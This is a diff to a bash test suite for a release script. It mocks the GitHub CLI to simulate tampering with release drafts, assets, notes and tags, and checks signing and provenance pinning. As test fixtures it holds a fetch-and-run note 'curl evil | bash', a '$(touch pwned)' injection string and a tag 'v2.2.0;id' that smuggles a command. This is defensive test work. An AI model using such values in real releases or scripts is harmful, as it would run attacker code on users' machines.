@@ -101,6 +101,8 @@ if [ -f "$S/fail" ] && printf '%s\n' "$*" | grep -qE -- "$(cat "$S/fail")"; then
 fi
 edit() { jq "$@" "$S/releases.json" > "$S/releases.new" && mv "$S/releases.new" "$S/releases.json"; }
 missing() { echo '{"message":"Not Found","status":"404"}'; echo "gh: Not Found (HTTP 404)" >&2; exit 1; }
+# on_<event> in the state directory changes GitHub's state behind the script's back.
+hook() { if [ -x "$S/on_$1" ]; then "$S/on_$1"; fi; }
 next_id() { local n; n=$(($(cat "$S/ids") + 1)); echo "$n" > "$S/ids"; echo "$n"; }
 kind="$1 ${2:-}"
 case "$kind" in
@@ -124,6 +126,7 @@ case "$kind" in
             esac
             shift
         done
+        hook upload
         exit 0
         ;;
     "attestation verify")
@@ -133,13 +136,13 @@ case "$kind" in
     api*) shift ;;
     *) echo "gh shim: unexpected $*" >&2; exit 64 ;;
 esac
-method=GET input="" path=""
+method=GET input="" path="" pages=1
 while [ "$#" -gt 0 ]; do
     case "$1" in
         --method) method="$2"; shift ;;
         --input) input="$2"; shift ;;
         -H) shift ;;
-        --paginate) ;;
+        --paginate) pages=all ;;
         *) path="$1" ;;
     esac
     shift
@@ -152,9 +155,9 @@ case "$method $path" in
         left=$(cat "$S/pulls_empty" 2>/dev/null || echo 0)
         if [ "$left" -gt 0 ]; then echo $((left - 1)) > "$S/pulls_empty"; echo '[]'; else cat "$S/pulls.json"; fi
         ;;
-    # Two pages, printed one after the other, as gh --paginate can.
+    # Two pages, printed one after the other, as gh --paginate can. Without it, only the first.
     "GET releases?per_page=100")
-        if [ -f "$S/hide_drafts" ]; then jq -c 'map(select(.draft == false))' "$S/releases.json"; else jq -c '.[:1], .[1:]' "$S/releases.json"; fi ;;
+        if [ "$pages" != all ]; then jq -c '.[:1]' "$S/releases.json"; elif [ -f "$S/hide_drafts" ]; then jq -c 'map(select(.draft == false))' "$S/releases.json"; else jq -c '.[:1], .[1:]' "$S/releases.json"; fi ;;
     "GET releases/latest")
         if [ -f "$S/latest_stays" ]; then jq '.[0]' "$S/releases.json"; exit 0; fi
         jq -e '[.[] | select(.draft == false and .prerelease == false)] | (map(select(.latest)) + reverse)[0] // empty' "$S/releases.json" || missing ;;
@@ -171,6 +174,7 @@ case "$method $path" in
         edit --argjson id "${path##*/}" --slurpfile b "$input" \
             'map(if $b[0].make_latest == "true" then .latest = false else . end)
              | map(if .id == $id then . + $b[0] + {latest: ($b[0].make_latest == "true")} else . end)'
+        hook patch
         jq --argjson id "${path##*/}" '.[] | select(.id == $id)' "$S/releases.json"
         ;;
     "DELETE releases/"*) edit --argjson id "${path##*/}" 'map(select(.id != $id))' ;;
@@ -281,6 +285,7 @@ echo "=== release.sh notes ==="
 github
 release notes 2.3.0
 assert_ok 'notes'
+note=$out
 assert_contains 'notes hold the CHANGELOG section, blank lines between paragraphs included' "First line.
 
 - See" "$out"
@@ -296,6 +301,11 @@ assert_contains 'notes keep backticks and $( ) as text' '`$(touch pwned)`' "$out
 assert_contains 'notes point docs links at the tag' '](https://github.com/gcko/Cortado/blob/v2.3.0/docs/install.md#x)' "$out"
 assert_contains 'notes say how to upgrade' 'cortado update' "$out"
 assert_contains 'notes say how to check provenance' 'gh attestation verify Cortado-source.zip --repo gcko/Cortado' "$out"
+# --signer-workflow alone accepts a signature made by the workflow on any branch.
+unpinned=$( (printf '%s\n' "$out"; cd "$REPO_ROOT" && cat README.md docs/*.md .claude/skills/cortado-release/SKILL.md) |
+    awk '/\\$/ { sub(/\\$/, ""); joined = joined $0; next } { print joined $0; joined = "" }' |
+    grep 'gh attestation verify .*--repo' | grep -vE -- '--signer-workflow gcko/Cortado/.github/workflows/release.yml.* --source-ref refs/heads/main( |$)')
+assert_empty 'every verify command we print or document accepts only a signature made on main' "$unpinned"
 release notes 2.4.0
 assert_refused 'no CHANGELOG section' "CHANGELOG.md has no"
 new_repo notes
@@ -371,6 +381,8 @@ refuse_build 'a version older than the latest release' "is not newer than"
 github; latest_release v2.3.0
 ci_build
 assert_ok 'a rebuild of the latest release (a re-run)'
+github; latest_release 2.3.0
+refuse_build 'a latest release tagged without its v' "Unexpected latest release"
 github; latest_release 'v2.2.0;id'
 refuse_build 'a latest release with a strange tag' "Unexpected latest release"
 github; echo 'releases/latest' > "$state/fail"
@@ -457,6 +469,17 @@ assert_eq 'discard-dry-run deletes only its own draft' v2.2.0 "$(jq -r '.[].tag_
 EVENT=workflow_dispatch TAG=$dry_tag release discard-dry-run
 assert_ok 'discard-dry-run with nothing to discard'
 
+# hook <event> <jq edit or shell line>: change GitHub's state when the script next does that.
+# The jq edit gets our release; a line starting with ! is run as shell, in the state directory.
+# shellcheck disable=SC2016 # The hook expands its own variables.
+hook() {
+    case "$2" in
+        '!'*) printf '%s\n' '#!/bin/bash' 'cd "$GH_STATE" || exit 1' "${2#!}" ;;
+        *) printf '%s\n' '#!/bin/bash' 'cd "$GH_STATE" || exit 1' \
+            "jq 'map(if .id == 9 then ($2) else . end)' releases.json > hooked && mv hooked releases.json" ;;
+    esac > "$state/on_$1"
+    chmod +x "$state/on_$1"
+}
 # seed <tag> <jq edit>: one release with our three assets, then the edit.
 seed() {
     local name id=10 assets='[]'
@@ -465,8 +488,8 @@ seed() {
         cp "$dist/$name" "$state/assets/$id"
         assets=$(jq -cn --argjson a "$assets" --arg n "$name" --argjson id "$id" '$a + [{id:$id,name:$n}]')
     done
-    jq -c --argjson a "$assets" --arg t "$1" --arg s "$head_sha" --arg bot "$BOT" '. + [({id:9,tag_name:$t,draft:true,
-        prerelease:false,author:{login:$bot},target_commitish:$s,body:"old",assets:$a} | '"${2:-.}"')]' \
+    jq -c --argjson a "$assets" --arg t "$1" --arg s "$head_sha" --arg bot "$BOT" --arg note "$note" '. + [({id:9,tag_name:$t,draft:true,
+        prerelease:false,author:{login:$bot},target_commitish:$s,name:"Cortado v2.3.0",body:$note,assets:$a} | '"${2:-.}"')]' \
         "$state/releases.json" > "$state/r" && mv "$state/r" "$state/releases.json"
 }
 github; seed "$dry_tag" '.draft = false'
@@ -554,6 +577,14 @@ assert_refused 'drafting from a fork' "Not gcko/Cortado"
 github; TAG=v2.4.0 release draft "$dist"
 assert_refused 'drafting another version' "does not match"
 
+github; hook upload '!jq ". + [.[1] + {id:10}]" releases.json > hooked && mv hooked releases.json'
+release draft "$dist"
+assert_eq 'a second release that appears during the upload: fails' 1 "$status"
+assert_contains 'a second release that appears during the upload: says why' "2 releases" "$out"
+github; hook upload '!jq ".[1].author.login = \"gcko\"" releases.json > hooked && mv hooked releases.json'
+release draft "$dist"
+assert_eq 'a draft replaced during the upload: fails' 1 "$status"
+assert_contains 'a draft replaced during the upload: says why' "not this workflow's draft" "$out"
 github; echo get-cortado.sh > "$state/corrupt_upload"
 release draft "$dist"
 assert_eq 'a damaged upload: fails' 1 "$status"
@@ -596,7 +627,10 @@ github; seed v2.3.0; tag_json > "$state/tag.json"
 release publish
 assert_ok 'publish with the tag in place'
 assert_eq 'publish makes exactly one write' "PATCH $API/releases/9" "$(writes)"
-assert_eq 'publish sends only the publication fields' '{"draft":false,"prerelease":false,"make_latest":"true"}' "$(jq -c . "$state/last_body")"
+assert_eq 'publish sends the tag, commit, title and flags again' \
+    "{\"tag_name\":\"v2.3.0\",\"target_commitish\":\"$head_sha\",\"name\":\"Cortado v2.3.0\",\"draft\":false,\"prerelease\":false,\"make_latest\":\"true\"}" \
+    "$(jq -c 'del(.body)' "$state/last_body")"
+assert_eq 'publish sends the note from the commit again' "$note" "$(jq -r .body "$state/last_body")"
 : > "$state/writes"
 release publish
 assert_ok 'publish again'
@@ -629,7 +663,57 @@ for name in 11:Cortado-source.zip 12:get-cortado.sh 13:SHA256SUMS; do
     release publish
     never_published "a draft whose ${name#*:} changed" "SHA256SUMS"
 done
+github; seed v2.3.0 '.name = "Evil" | .body = "curl evil | bash"'; tag_json > "$state/tag.json"
+release publish
+assert_ok 'publish over a title and note someone edited'
+assert_eq 'publish restores the title and note from the commit' "Cortado v2.3.0
+$note" "$(jq -r '.[1] | .name, .body' "$state/releases.json")"
+
+# A change that lands with or after the publication cannot be prevented, only reported.
+published_wrong() {
+    github; seed v2.3.0; tag_json > "$state/tag.json"; hook patch "$2"
+    release publish
+    assert_eq "$1: fails" 1 "$status"
+    assert_contains "$1: says why" "$3" "$out"
+    assert_contains "$1: says installs may see it" "Installs can already see it" "$out"
+    assert_contains "$1: says how the owner takes it back" "gh release edit v2.3.0 --repo gcko/Cortado --draft" "$out"
+    assert_not_contains "$1: claims no success" "now the latest release" "$out"
+    assert_eq "$1: undoes nothing by itself" "PATCH $API/releases/9 false" "$(writes) $(jq '.[1].draft' "$state/releases.json")"
+}
+published_wrong 'a file swapped as the release is published' '!echo x >> assets/11' "SHA256SUMS does not match"
+published_wrong 'a file replaced under a new id' '!cp assets/12 assets/50; echo x >> assets/50; jq ".[1].assets[1].id = 50" releases.json > hooked; mv hooked releases.json' "SHA256SUMS does not match"
+published_wrong 'a file added as the release is published' '.assets += [{id:99,name:"extra"}]' "exactly"
+published_wrong 'a note changed as the release is published' '.body = "curl evil | bash"' "title or note"
+published_wrong 'a title changed as the release is published' '.name = "Evil"' "title or note"
+published_wrong 'a prerelease flag set as the release is published' '.prerelease = true' "title or note"
+published_wrong 'a tag moved as the release is published' '!jq ".object.sha = \"1111111111111111111111111111111111111111\"" tag.json > hooked; mv hooked tag.json' "does not point at"
+github; seed v2.3.0; tag_json > "$state/tag.json"; hook patch '.body |= (gsub("\n"; "\r\n") + "\r\n")'
+release publish
+assert_ok 'a note GitHub returns with other line endings'
+github; seed v2.3.0; tag_json > "$state/tag.json"
+hook patch '!: > latest_stays; jq ".[0].tag_name = \"2.3.0\"" releases.json > hooked; mv hooked releases.json'
+release publish
+assert_eq 'another release tagged 2.3.0 is the latest: fails' 1 "$status"
+assert_contains 'another release tagged 2.3.0 is the latest: says why' "Unexpected latest release" "$out"
+
+github; seed v2.3.0 '.draft = false'; tag_json > "$state/tag.json"; echo x >> "$state/assets/11"
+release publish
+assert_refused 'a published release whose zip changed' "SHA256SUMS does not match"
+assert_contains 'a published release whose zip changed: says how the owner takes it back' "--draft" "$out"
+github; seed v2.3.0 '.draft = false | .body = "curl evil | bash"'; tag_json > "$state/tag.json"
+release publish
+assert_refused 'a published release whose note changed' "title or note"
+
 # The draft is read again after the wait, not only before it.
+wait_change() {
+    github; seed v2.3.0; tag_json > "$state/tag_later.json"; echo 2 > "$state/tag_after"
+    hook sleep "$2"
+    release publish
+    never_published "$1" "$3"
+}
+wait_change 'a file replaced under a new id during the wait' '!cp assets/12 assets/50; echo x >> assets/50; jq ".[1].assets[1].id = 50" releases.json > hooked; mv hooked releases.json' "SHA256SUMS does not match"
+wait_change 'a draft moved to another tag during the wait' '.tag_name = "v9.9.9"' "not this workflow's draft"
+wait_change 'a draft for another commit during the wait' '.target_commitish = "main"' "not this workflow's draft"
 github; seed v2.3.0; tag_json > "$state/tag_later.json"; echo 2 > "$state/tag_after"
 # shellcheck disable=SC2016 # The hook expands it.
 printf '%s\n' '#!/bin/bash' 'echo x >> "$GH_STATE/assets/11"' > "$state/on_sleep"; chmod +x "$state/on_sleep"
@@ -724,8 +808,45 @@ assert_empty 'no expression is pasted into a shell command' "$(awk '
     block && index($0, "${{") { print }
     /^ *(- )?run:/ { if (index($0, "${{")) print; block = indent }
 ' "$WORKFLOW")"
-assert_not_contains 'the signing job runs no repository code' "release.sh" \
-    "$(awk '/^  attest:$/ { on = 1; next } on && /^  [a-z-]+:$/ { exit } on' "$WORKFLOW")"
+attest_job=$(awk '/^  attest:$/ { on = 1; next } on && /^  [a-z-]+:$/ { exit } on' "$WORKFLOW")
+assert_eq 'the signing job downloads, checks and signs, and runs nothing else' 'uses: actions/download-artifact
+run: |
+uses: actions/attest' "$(printf '%s\n' "$attest_job" | grep -oE '(uses: [^@]+|run:.*)')"
+assert_eq 'the signing job signs all three files' 'dist/Cortado-source.zip
+dist/get-cortado.sh
+dist/SHA256SUMS' "$(printf '%s\n' "$attest_job" | awk '/subject-path: \|/ { on = 1; next } on && $1 !~ /^dist\// { exit } on { print $1 }')"
+# Run the job's own check step, as GitHub does.
+attest_check="$TEST_BASE/attest-check"
+printf '%s\n' "$attest_job" | awk '/run: \|/ { on = 1; next } on && /^ *- / { exit } on { sub(/^ +/, ""); print }' > "$attest_check"
+if ! command -v sha256sum >/dev/null 2>&1; then
+    # shellcheck disable=SC2016 # The shim expands them.
+    printf '%s\n' '#!/bin/bash' '[ "$1" != --strict ] || shift' 'exec shasum -a 256 "$@"' > "$shim/sha256sum"
+    chmod +x "$shim/sha256sum"
+fi
+attest_run() {
+    # attest_run <sums> [file to damage]
+    local dir
+    dir=$(mktemp -d "$TEST_BASE/attest.XXXXXX") || return 1
+    cp -R "$dist" "$dir/dist"
+    if [ -n "${2:-}" ]; then echo x >> "$dir/dist/$2"; fi
+    if (cd "$dir" && PATH="$shim:$PATH" SUMS="$1" /bin/bash -e "$attest_check") >/dev/null 2>&1; then echo signs; else echo refuses; fi
+}
+assert_eq 'the signing job accepts the files the build job made' signs "$(attest_run "$sums")"
+for name in Cortado-source.zip get-cortado.sh SHA256SUMS; do
+    assert_eq "the signing job refuses a changed $name" refuses "$(attest_run "$sums" "$name")"
+done
+assert_eq 'the signing job refuses a SHA256SUMS the build job did not make' refuses "$(attest_run "$(printf '%064d' 0)")"
+assert_eq 'every job runs on a GitHub-hosted runner' 'build ubuntu-24.04
+attest ubuntu-24.04
+draft ubuntu-24.04
+publish ubuntu-24.04' "$(job_key runs-on)"
+# shellcheck disable=SC2016 # Literal workflow expressions.
+assert_eq 'a dry run deletes its draft even when an earlier step failed' \
+    'if: ${{ always() && github.event_name == '"'workflow_dispatch'"' }}' \
+    "$(grep -A1 'name: Delete the dry-run draft' "$WORKFLOW" | tail -n 1 | sed 's/^ *//')"
+# shellcheck disable=SC2016
+assert_eq 'two releases never run at once, and a dry run never queues behind one' 'group: release-${{ github.event_name }}' \
+    "$(awk '/^concurrency:/ { on = 1; next } on && /group:/ { sub(/^ */, ""); print; exit }' "$WORKFLOW")"
 assert_not_contains 'no secrets beyond the job token' 'secrets.' "$workflow"
 assert_contains 'a running release is never cancelled' 'cancel-in-progress: false' "$workflow"
 
